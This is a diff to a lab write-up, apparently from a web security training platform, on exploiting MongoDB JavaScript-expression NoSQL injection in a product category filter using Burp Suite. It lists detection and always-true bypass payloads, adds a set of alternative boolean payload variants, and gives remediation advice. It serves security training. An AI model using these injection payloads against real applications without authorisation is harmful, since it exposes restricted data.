@@ -12,7 +12,7 @@ Exploit a MongoDB NoSQL injection vulnerability in the product category filter t
 1. Open the lab in Burp Browser and click a product category.
 2. Navigate to **Proxy > HTTP history** and send the category filter request to Burp Repeater.
 3. Test a single quote (`'`) in the category parameter. Observe the JavaScript syntax error.
-4. Test the following payload to check whether server-side injection is possible:
+4. Test a valid expression:
 
 ```text
 Gifts'+'
@@ -24,13 +24,11 @@ Gifts'+'
 ```text
 Gifts' && 0 && 'x
 ```
-Result: No products are returned.
 
 **True condition:**
 ```text
 Gifts' && 1 && 'x
 ```
-Result: Products from the Gifts category are returned.
 
 6. Use an always-true condition to bypass the category restriction:
 
@@ -42,7 +40,7 @@ Gifts'||1||'
 8. Right-click the response and select **Show response in browser**.
 9. Copy the URL and open it in Burp Browser. Verify that unreleased products are displayed.
 
-## Payloads
+## Main Payloads
 
 | Purpose | Payload |
 |---|---|
@@ -52,18 +50,51 @@ Gifts'||1||'
 | True condition | `Gifts' && 1 && 'x` |
 | Always true | `Gifts'||1||'` |
 
+## Alternative Payloads
+
+Additional JavaScript-expression variations for testing similar injection behavior:
+
+**1. Boolean OR conditions**
+```text
+Gifts' || true || '
+Gifts' || 1==1 || '
+Gifts' || 2>1 || '
+```
+
+**2. Boolean AND conditions**
+```text
+Gifts' && true && 'x
+Gifts' && 1==1 && 'x
+Gifts' && 2>1 && 'x
+```
+
+**3. False conditions**
+```text
+Gifts' && false && 'x
+Gifts' && 1==2 && 'x
+Gifts' && 0==1 && 'x
+```
+
+**4. String concatenation tests**
+```text
+Gifts'+'
+Gifts'+'x
+```
+
+**Note:** Alternative payloads are testing variations, not confirmed working solutions for every MongoDB-backed application. Their success depends on the application's query construction and JavaScript evaluation context.
+
 ## Key Findings
 
 - **Database:** MongoDB
 - **Vulnerability:** NoSQL Injection
 - **Injection Type:** JavaScript expression injection
 - **Impact:** Unauthorized access to unreleased products.
-- Boolean conditions can be used to identify and manipulate query behavior.
+- Boolean conditions can manipulate query behavior.
 
 ## Remediation
 
-- Validate and sanitize user input.
+- Validate user input and enforce expected data types.
 - Avoid dynamically constructing database queries from untrusted input.
 - Use safe query construction.
-- Restrict JavaScript execution in database queries where possible.
+- Restrict server-side JavaScript execution in database queries where possible.
 - Apply least-privilege database permissions.
